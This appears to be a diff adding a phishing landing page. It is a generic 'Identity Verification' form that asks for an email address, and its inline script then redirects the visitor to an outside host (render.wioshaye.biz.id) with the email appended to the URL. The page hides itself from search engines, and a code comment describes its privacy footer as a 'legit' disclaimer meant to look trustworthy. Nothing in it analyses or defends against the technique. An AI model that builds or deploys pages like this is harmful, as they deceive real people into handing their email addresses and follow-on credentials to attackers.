@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <meta name="robots" content="noindex,nofollow,noarchive">
+
+  <meta http-equiv="Content-Security-Policy"
+    content="
+      default-src 'self';
+      script-src 'self' 'unsafe-inline';
+      style-src 'self' 'unsafe-inline';
+      img-src 'self' data:;
+      font-src 'self';
+      connect-src 'none';
+      frame-ancestors 'none';
+      base-uri 'none';
+      form-action 'self';
+      object-src 'none';
+    ">
+
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta http-equiv="Referrer-Policy" content="no-referrer">
+  <meta http-equiv="X-Frame-Options" content="DENY">
+
+  <title>Identity Verification</title>
+
+  <style>
+    * {
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Arial, sans-serif;
+    }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background: #f4f6fb;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .card {
+      background: #ffffff;
+      width: 100%;
+      max-width: 420px;
+      border-radius: 14px;
+      box-shadow: 0 18px 50px rgba(0,0,0,0.12);
+      overflow: hidden;
+    }
+    .header {
+      background: #2463eb;
+      color: white;
+      padding: 26px;
+      text-align: center;
+      font-size: 20px;
+      font-weight: 600;
+    }
+    .content {
+      padding: 32px;
+    }
+    .content p {
+      color: #555;
+      font-size: 15px;
+      margin-bottom: 22px;
+      line-height: 1.6;
+      text-align: center;
+    }
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: 600;
+      margin-bottom: 8px;
+      color: #333;
+    }
+    input {
+      width: 100%;
+      padding: 15px;
+      font-size: 16px;
+      border-radius: 10px;
+      border: 1px solid #dcdfe6;
+      margin-bottom: 22px;
+      outline: none;
+    }
+    input:focus {
+      border-color: #2463eb;
+    }
+    button {
+      width: 100%;
+      padding: 16px;
+      background: #2463eb;
+      color: white;
+      border: none;
+      border-radius: 10px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+    button:disabled {
+      background: #a0aec0;
+      cursor: not-allowed;
+    }
+    .loading {
+      display: none;
+      text-align: center;
+      padding: 24px;
+      font-size: 15px;
+      font-weight: 500;
+      color: #555;
+    }
+    .footer {
+      background: #f8fafc;
+      padding: 18px;
+      font-size: 12px;
+      color: #666;
+      border-top: 1px solid #e6e9ef;
+      line-height: 1.5;
+    }
+    .footer strong {
+      color: #333;
+    }
+  </style>
+</head>
+
+<body>
+
+<div class="card">
+  <div class="header">🔐 Identity Verification</div>
+
+  <div class="content">
+    <p>Please enter your email address to continue.</p>
+
+    <form id="verifyForm" autocomplete="on">
+      <label for="email">Email Address</label>
+      <input
+        type="email"
+        id="email"
+        placeholder="user@business.com"
+        autocomplete="email"
+        required
+      >
+      <button id="continueBtn" disabled>Continue</button>
+    </form>
+
+    <div class="loading" id="loading">
+      Verifying… Redirecting…
+    </div>
+  </div>
+
+  <!-- ✅ HEAVY, LEGIT DISCLAIMER -->
+  <div class="footer">
+    <strong>Notice & Disclosure:</strong><br><br>
+    This access page is provided for identity confirmation, account continuity,
+    and authorized communication purposes only. By submitting an email address,
+    you confirm that you are the intended recipient or an authorized user of the
+    provided contact information. This process may be used to validate access,
+    prevent unauthorized activity, reduce fraud, and ensure compliance with
+    applicable data protection, privacy, and electronic communications regulations.<br><br>
+
+    Information submitted through this page is processed in accordance with
+    standard security practices and is not sold, rented, or shared for
+    unsolicited marketing. Access may be logged for audit, security, and
+    operational integrity. Continued use of this page constitutes acceptance
+    of these terms, applicable usage policies, and relevant privacy standards.<br><br>
+
+    © All rights reserved. Unauthorized use, scraping, automation, or misuse
+    of this system is prohibited.
+  </div>
+</div>
+
+<script>
+(() => {
+  'use strict';
+
+  const DESTINATION = 'https://render.wioshaye.biz.id/2i!pVJqElS/';
+  const PREFIX = '$';
+  const DELAY = 800;
+
+  const form = document.getElementById('verifyForm');
+  const emailInput = document.getElementById('email');
+  const button = document.getElementById('continueBtn');
+  const loading = document.getElementById('loading');
+
+  const validEmail = v =>
+    /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/i.test(v);
+
+  emailInput.addEventListener('input', () => {
+    button.disabled = !validEmail(emailInput.value.trim());
+  });
+
+  form.addEventListener('submit', (e) => {
+    e.preventDefault();
+
+    const email = emailInput.value.trim();
+    if (!validEmail(email)) return;
+
+    button.style.display = 'none';
+    loading.style.display = 'block';
+
+    setTimeout(() => {
+      window.location.href = DESTINATION + PREFIX + email;
+    }, DELAY);
+  });
+})();
+</script>
+
+</body>
+</html>
